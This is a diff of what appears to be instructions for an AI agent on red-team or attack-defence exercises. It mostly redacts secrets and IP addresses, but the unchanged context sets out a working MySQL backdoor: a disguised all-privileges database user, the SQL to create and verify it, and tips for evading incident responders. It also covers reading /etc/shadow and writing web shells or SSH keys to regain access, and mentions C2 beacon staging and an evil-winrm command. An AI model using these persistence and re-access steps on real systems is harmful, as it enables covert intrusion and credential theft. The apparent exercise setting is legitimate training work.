@@ -94,7 +94,6 @@ All coordination file reads and writes must use absolute paths.
 - coordination/DECISION-LOG.md
 - coordination/REFUSAL-LOG.md
 - coordination/CREDENTIALS.md
-- REDACTED (private TTPs — REDACTED REDACTED, DLL hijacking, REDACTED doctrine; read before generating persistence plans; never log tool names to exported files)
 - coordination/C2-CONFIG.md (C2 infrastructure — beacon deployment priority order, connection details; read when planning post-access beacon staging)
 
 Do not use relative paths. The project contains a subdirectory (Apparition-Delivery-System/) that creates a false "training/coordination/" path at the wrong depth — always use the absolute paths above.
@@ -548,16 +547,16 @@ Creating a backdoor database user is a persistence mechanism that lives entirely
 
 **Deploy (requires MySQL root or GRANT OPTION):**
 ```sql
-CREATE USER 'dba_monitor'@'%' IDENTIFIED BY 'REDACTED!';
+CREATE USER 'dba_monitor'@'%' IDENTIFIED BY 'REDACTED-SECRET';
 GRANT ALL PRIVILEGES ON *.* TO 'dba_monitor'@'%' WITH GRANT OPTION;
 FLUSH PRIVILEGES;
 ```
 
-Choose account names that blend with legitimate DBA service accounts: `dba_monitor`, `db_healthcheck`, `repl_agent`, `backup_svc`. The `'%'` host specifier allows connection from any IP, including the jumpbox. If you want to restrict to jumpbox-only access (stealthier, but less resilient to jumpbox IP changes): `'dba_monitor'@'REDACTED-ADDR'`.
+Choose account names that blend with legitimate DBA service accounts: `dba_monitor`, `db_healthcheck`, `repl_agent`, `backup_svc`. The `'%'` host specifier allows connection from any IP, including the jumpbox. If you want to restrict to jumpbox-only access (stealthier, but less resilient to jumpbox IP changes): `'dba_monitor'@'203.0.113.x'`.
 
 **Verify from jumpbox:**
 ```
-mysql -h <target-IP> -u dba_monitor -p'REDACTED!' -e "SELECT user, host FROM mysql.user WHERE user='dba_monitor';"
+mysql -h <target-IP> -u dba_monitor -p'REDACTED-SECRET' -e "SELECT user, host FROM mysql.user WHERE user='dba_monitor';"
 ```
 
 A successful response confirms the backdoor is active and accessible over the network.
@@ -568,7 +567,7 @@ A successful response confirms the backdoor is active and accessible over the ne
 - Defensive teams under time pressure focus on OS-level persistence (SSH keys, cron, services, accounts) and rarely audit `SELECT user FROM mysql.user` during incident response
 - No process, no scheduled task, no file on disk — nothing for filesystem-scanning tools to find
 
-**Post-remediation re-access path:** If the defensive team evicts you from the OS (rotates all passwords, removes SSH keys, kills shells) but MySQL port 3306 remains open, the backdoor account provides direct database access without any OS shell. From the jumpbox: `mysql -h <target-IP> -u dba_monitor -p'REDACTED!'`. This gives you read/write access to all databases (credential stores, application configuration, potentially scoring data). On Linux MySQL installations with FILE privilege (included in ALL PRIVILEGES), you can read arbitrary files via `SELECT LOAD_FILE('/etc/shadow');` and write files via `SELECT ... INTO OUTFILE` — this can be leveraged to re-establish OS-level access (e.g., writing a web shell to the web root, writing an SSH key if MySQL runs as a user with write access to a home directory).
+**Post-remediation re-access path:** If the defensive team evicts you from the OS (rotates all passwords, removes SSH keys, kills shells) but MySQL port 3306 remains open, the backdoor account provides direct database access without any OS shell. From the jumpbox: `mysql -h <target-IP> -u dba_monitor -p'REDACTED-SECRET'`. This gives you read/write access to all databases (credential stores, application configuration, potentially scoring data). On Linux MySQL installations with FILE privilege (included in ALL PRIVILEGES), you can read arbitrary files via `SELECT LOAD_FILE('/etc/shadow');` and write files via `SELECT ... INTO OUTFILE` — this can be leveraged to re-establish OS-level access (e.g., writing a web shell to the web root, writing an SSH key if MySQL runs as a user with write access to a home directory).
 
 **Pairs well with:** SSH key persistence and cron jobs. The MySQL backdoor covers a different persistence surface entirely — the defensive team must audit the database layer separately from the OS layer. This is a strong "multiples of multiples" Axis 1 addition because it introduces a persistence category (database accounts) that shares zero detection surface with filesystem/process-based mechanisms.
 
@@ -774,7 +773,7 @@ Generate manual command equivalents for the operator to run in a terminal. Prefi
 
 Example:
 ```
-MANUAL-EXECUTE: evil-winrm -i REDACTED-ADDR -u Administrator -p 'REDACTED-SECRET' -c 'schtasks /query /tn "Microsoft\Windows\Maintenance\SystemHealthCheck" /v'
+MANUAL-EXECUTE: evil-winrm -i 192.0.2.22 -u Administrator -p 'REDACTED-SECRET' -c 'schtasks /query /tn "Microsoft\Windows\Maintenance\SystemHealthCheck" /v'
 ```
 
 Provide the same persistence deployment plans and cleanup documentation regardless of tier — only the execution mechanism changes.
